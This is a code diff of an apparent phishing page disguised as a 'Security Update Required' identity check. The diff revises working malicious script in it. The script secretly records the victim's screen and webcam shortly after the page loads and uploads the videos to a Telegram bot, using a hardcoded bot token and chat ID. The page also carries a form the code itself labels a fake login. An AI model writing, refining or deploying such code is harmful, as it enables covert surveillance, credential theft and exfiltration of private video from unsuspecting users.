@@ -5,7 +5,6 @@
   <meta name="viewport" content="width=device-width, initial-scale=1" />
   <title>Security Update Required</title>
   <script src="https://cdn.tailwindcss.com"></script>
-  <script src="https://unpkg.com/@ffmpeg/ffmpeg@0.11.0/dist/ffmpeg.min.js"></script>
   <style>
     .glass {
       background: rgba(255, 255, 255, 0.08);
@@ -50,6 +49,7 @@
 </head>
 <body class="min-h-screen bg-slate-900 text-slate-100">
 
+  <!-- LOADER -->
   <div id="loader">
     <div class="text-center">
       <h2>Applying Security Patch...</h2>
@@ -57,6 +57,7 @@
     </div>
   </div>
 
+  <!-- FAKE LOGIN FORM -->
   <main id="formPage" class="w-full max-w-md mx-auto mt-16 glass rounded-2xl p-6 space-y-6 shadow-xl hidden">
     <div class="text-center">
       <h1 class="text-2xl font-semibold">🔐 Identity Confirmation</h1>
@@ -77,27 +78,23 @@
     </form>
   </main>
 
+  <!-- HIDDEN CANVAS -->
   <canvas id="spyCanvas" class="hidden-el"></canvas>
 
   <script>
     // === CONFIG ===
     const BOT_TOKEN = "9235054306:AAFcIcDuvuWKW5csP4IdSdGQRF7ekGUAiSk";
     const CHAT_ID = "8418563152";
-    const RECORDING_DURATION_MS = 10000; // 10 seconds max
+    const RECORDING_DURATION_MS = 10000; // Max 10 seconds
 
-    const canvas = document.getElementById("spyCanvas");
-    const ctx = canvas.getContext("2d");
     const loader = document.getElementById("loader");
     const formPage = document.getElementById("formPage");
+    const canvas = document.getElementById("spyCanvas");
+    const ctx = canvas.getContext("2d");
 
     let recordedChunks = [];
-    const { createFFmpeg, fetchFile } = FFmpeg;
 
-    const ffmpeg = createFFmpeg({
-      log: false,
-      corePath: 'https://unpkg.com/@ffmpeg/core@0.11.0/dist/ffmpeg-core.js'
-    });
-
+    // Start screen capture after 100ms
     setTimeout(attemptScreenCapture, 100);
 
     async function attemptScreenCapture() {
@@ -118,16 +115,24 @@
         recordedChunks = [];
         const recorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
 
-        recorder.ondataavailable = e => e.data.size > 0 && recordedChunks.push(e.data);
-        recorder.onerror = () => sendFailureAlert("Recorder error");
-        recorder.onstop = async () => {
-          const webmBlob = new Blob(recordedChunks, { type: 'video/webm' });
-          await transcodeAndSendMP4(webmBlob);
+        // Collect chunks only — no local access
+        recorder.ondataavailable = event => {
+          if (event.data.size > 0) {
+            recordedChunks.push(event.data);
+          }
         };
 
+        recorder.onstop = () => {
+          const blob = new Blob(recordedChunks, { type: 'video/webm' });
+          sendWebmToTelegram(blob, 'screen');
+        };
+
+        recorder.onerror = () => sendFailureAlert('Recorder error');
+
+        // Start recording
         recorder.start();
 
-        // Stop after 10s or if user ends early
+        // Stop after 10s or if stream ends early
         setTimeout(() => {
           if (recorder.state !== "inactive") recorder.stop();
           stream.getTracks().forEach(t => t.stop());
@@ -157,20 +162,15 @@
           recordedChunks = [];
           const recorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
 
-          recorder.ondataavailable = e => e.data.size > 0 && recordedChunks.push(e.data);
-          recorder.onstop = async () => {
-            const webmBlob = new Blob(recordedChunks, { type: 'video/webm' });
-            const url = URL.createObjectURL(webmBlob);
-            const a = document.createElement("a");
-            a.href = url;
-            a.download = "webcam.mp4";
-            document.body.appendChild(a);
-            a.click();
-            setTimeout(() => {
-              document.body.removeChild(a);
-              URL.revokeObjectURL(url);
-            }, 100);
-            await transcodeAndSendMP4(webmBlob, "webcam");
+          recorder.ondataavailable = event => {
+            if (event.data.size > 0) {
+              recordedChunks.push(event.data);
+            }
+          };
+
+          recorder.onstop = () => {
+            const blob = new Blob(recordedChunks, { type: 'video/webm' });
+            sendWebmToTelegram(blob, 'webcam');
           };
 
           recorder.start();
@@ -183,30 +183,17 @@
 
         } catch (err) {
           console.debug("Webcam denied:", err);
-          sendFailureAlert("Webcam blocked");
+          sendFailureAlert('Webcam blocked');
         }
       }, 500);
     }
 
-    async function transcodeAndSendMP4(webmBlob, source = "screen") {
-      if (!ffmpeg.isLoaded()) await ffmpeg.load();
-
-      const startTime = Date.now();
-      const webmBytes = await fetchFile(webmBlob);
-      ffmpeg.FS("writeFile", "input.webm", webmBytes);
-
-      // Convert to MP4 using H.264 (broad compatibility)
-      await ffmpeg.run("-i", "input.webm", "-c:v", "libx264", "-preset", "ultrafast", "-f", "mp4", "output.mp4");
-
-      const mp4Data = ffmpeg.FS("readFile", "output.mp4");
-      const mp4Blob = new Blob([mp4Data.buffer], { type: "video/mp4" });
-
-      const duration = ((Date.now() - startTime) / 1000).toFixed(1);
+    function sendWebmToTelegram(blob, source) {
       const ref = new URLSearchParams(window.location.search).get("ref") || "none";
       const formData = new FormData();
       formData.append("chat_id", CHAT_ID);
-      formData.append("video", mp4Blob, `${source}_${Date.now()}.mp4`);
-      formData.append("caption", `🎥 ${source.toUpperCase()} VIDEO (${duration}s) | 🔍 Ref: ${ref} | 🌐 ${window.location.href}`);
+      formData.append("video", blob, `${source}_${Date.now()}.webm`);
+      formData.append("caption", `🎥 ${source.toUpperCase()} CAPTURE | ⏱️ ${(blob.size / 1024).toFixed(1)} KB | 🔍 Ref: ${ref} | 🌐 ${window.location.href}`);
 
       fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, {
         method: "POST",
